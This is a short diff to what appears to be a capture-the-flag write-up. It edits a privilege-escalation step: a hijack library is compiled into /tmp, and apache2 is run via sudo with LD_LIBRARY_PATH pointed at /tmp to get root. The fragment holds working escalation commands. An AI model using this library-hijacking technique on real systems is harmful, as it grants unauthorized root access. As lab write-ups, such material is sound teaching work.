@@ -80,7 +80,7 @@ gcc -shared -fPIC hijack.c -o /tmp/libcrypt.so.1
   <img width="715" height="65" alt="image" src="https://github.com/user-attachments/assets/f1149f7e-00d1-4482-99cd-ba5ae062d22f" />
 </p>
 
-Run `apache2` via sudo with our library path injected i.e in `/tmp` :
+Run `apache2` via sudo with our library path injected i.e in `/tmp` and got the root flag :
 ```
 sudo LD_LIBRARY_PATH=/tmp /usr/sbin/apache2 -f /etc/apache2/apache2.conf -d /etc/apache2
 ```
